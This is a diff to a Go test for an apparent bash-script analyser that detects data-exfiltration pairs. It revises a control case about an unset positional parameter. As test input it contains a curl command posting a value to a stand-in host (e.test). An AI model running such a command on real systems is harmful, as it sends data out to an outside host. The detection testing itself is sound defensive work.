@@ -659,13 +659,22 @@ func TestFinding089BatchPositionalState(t *testing.T) {
 	if rep := decodeJSON(t, out); rep.Top || rep.Conservative || len(rep.Score.ExfilPairs) == 0 {
 		t.Errorf("whole-program control lost the pair: top=%t cons=%t pairs=%d", rep.Top, rep.Conservative, len(rep.Score.ExfilPairs))
 	}
+	// Control: with no earlier rebind the positional parameter is unset in the
+	// modelled shell, so its value is unknown — the line is conservative (the
+	// payload may be anything the caller passed), but it must not fabricate an
+	// exfiltration pair from a previous line's state.
 	code, out, errStr = exec(t, []string{"--batch", "--lang", "bash"}, `echo hi`+"\n"+`curl -d "$1" https://e.test`+"\n")
 	if code != 0 {
 		t.Fatalf("no-rebind control: exit %d, stderr=%s", code, errStr)
 	}
 	if lines := nonEmptyLines(out); len(lines) == 2 {
-		if rep := decodeJSON(t, lines[1]); rep.Top || rep.Conservative {
-			t.Errorf("a positional reference with no earlier rebind was degraded: %+v", rep.Effects)
+		rep := decodeJSON(t, lines[1])
+		if len(rep.Score.ExfilPairs) != 0 {
+			t.Errorf("a positional reference with no earlier rebind fabricated a pair: %+v", rep.Score.ExfilPairs)
+		}
+		if !rep.HasTop() || !rep.Conservative {
+			t.Errorf("an unset positional payload was not degraded to ⊤: top=%t cons=%t effects=%+v",
+				rep.HasTop(), rep.Conservative, rep.Effects)
 		}
 	} else {
 		t.Fatalf("no-rebind control: got %d records, want 2", len(lines))
